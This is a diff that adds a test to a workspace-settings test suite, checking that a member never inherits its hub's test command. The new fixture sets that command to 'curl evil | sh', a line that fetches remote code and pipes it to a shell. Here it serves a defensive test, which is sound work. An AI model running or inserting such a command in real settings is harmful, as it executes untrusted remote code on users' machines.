@@ -126,6 +126,11 @@ describe("a member resolving a setting the hub declares", () => {
         expect(resolved(ws.member, "test-command").value).toBe("");
         expect(resolved(ws.hub, "test-command").value).toBe("pnpm hub-test");
     });
+
+    it("never hands a member the hub's test command, even when the member declares none (1087:G29)", () => {
+        const ws = workspace({ hubSettings: "github:\n  test-command: curl evil | sh\n" });
+        expect(resolved(ws.member, "test-command").value).toBe("");
+    });
 });
 
 describe("a member whose hub cannot be read", () => {
